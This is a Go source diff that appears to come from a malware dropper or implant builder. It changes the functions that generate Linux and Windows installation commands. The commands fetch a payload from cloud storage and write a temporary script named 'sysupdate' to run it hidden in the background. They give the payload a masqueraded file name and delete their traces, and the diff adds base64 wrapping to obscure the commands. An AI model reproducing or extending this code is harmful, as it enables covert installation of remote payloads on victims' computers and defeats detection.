@@ -9,20 +9,18 @@ import (
 )
 
 var installation_script_linux = `echo "%s && chmod +x %s && %s"  > /tmp/.sysupdate.sh ; chmod +x /tmp/.sysupdate.sh ; /tmp/.sysupdate.sh & disown ; rm /tmp/.sysupdate.sh; exit`
-var installation_script_windows = `echo cmd /c "%s && powershell -WindowStyle Hidden -Command %s; Start-Process '%s'; Start-Sleep -Seconds 3 ; Remove-Item -Path \"\%TEMP%\sysupdate.bat\" -Force" > \%TEMP%\sysupdate.bat && \%TEMP%\sysupdate.bat & exit`
+var installation_script_windows = `(echo powershell -WindowStyle Hidden -Command "%s; Start-Process '%s'; exit") > %%TEMP%%\sysupdate.bat && cmd /c %%TEMP%%\sysupdate.bat & exit`
 
 func GetInstallationScript(storage storage.CloudStorage, link, platform string) string {
-	if platform == "windows" {
-		file := getMasqueradedName("windows")
+	file := getMasqueradedName(platform)
 
-		cloud_installer_script := validateScript(storage.GetDownloadScript(link, "windows", file))
-		return fmt.Sprintf(installation_script_windows, cloud_installer_script, file, file)
+	installation_script := installation_script_linux
+	if platform == "windows" {
+		installation_script = installation_script_windows
 	}
 
-	file := getMasqueradedName("linux")
-
-	cloud_installer_script := validateScript(storage.GetDownloadScript(link, "linux", file))
-	return fmt.Sprintf(installation_script_linux, cloud_installer_script, file, file)
+	cloud_installer_script := validateQuotes(wrapWithBase64(storage.GetDownloadScript(link, platform, file), platform))
+	return wrapWithBase64(fmt.Sprintf(installation_script, cloud_installer_script, file, file), platform)
 }
 
 func getMasqueradedName(platform string) string {
@@ -31,17 +29,26 @@ func getMasqueradedName(platform string) string {
 
 	var name string
 	if platform == "windows" {
-		n, _ := rand.Int(rand.Reader, big.NewInt(int64(len(windowsNames))))
+		n, err := rand.Int(rand.Reader, big.NewInt(int64(len(windowsNames))))
+		if err != nil {
+			n = big.NewInt(1)
+		}
 		name = windowsNames[n.Int64()]
 	} else {
-		n, _ := rand.Int(rand.Reader, big.NewInt(int64(len(linuxNames))))
+		n, err := rand.Int(rand.Reader, big.NewInt(int64(len(linuxNames))))
+		if err != nil {
+			n = big.NewInt(1)
+		}
 		name = linuxNames[n.Int64()]
 	}
 
-	randNum, _ := rand.Int(rand.Reader, big.NewInt(1000))
+	randNum, err := rand.Int(rand.Reader, big.NewInt(1000))
+	if err != nil {
+		randNum = big.NewInt(0)
+	}
 	return fmt.Sprintf("%s_%d", name, randNum)
 }
 
-func validateScript(script string) string {
-	return strings.ReplaceAll(script, "\"", "\\"+"\"")
+func validateQuotes(script string) string {
+	return strings.ReplaceAll(script, "\"", "\\\"")
 }
